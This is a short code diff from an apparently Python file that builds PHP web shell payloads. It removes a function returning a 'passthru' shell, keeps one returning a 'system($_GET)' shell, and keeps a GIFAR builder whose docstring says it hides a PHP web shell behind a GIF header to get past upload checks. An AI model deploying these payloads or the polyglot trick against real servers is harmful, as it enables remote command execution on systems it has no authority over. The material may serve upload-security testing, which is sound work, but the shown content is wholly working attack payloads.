@@ -690,9 +690,6 @@ def _php_shell() -> bytes:
     o = b"<?" + b"php"
     return o + b" system($_GET['c']); ?>"
 
-def _php_passthru() -> bytes:
-    o = b"<?" + b"php"
-    return o + b" passthru($_REQUEST['x']); ?>"
 
 def _make_gifar() -> bytes:
     """GIF header + PHP webshell body — accepted as GIF, executed as PHP."""
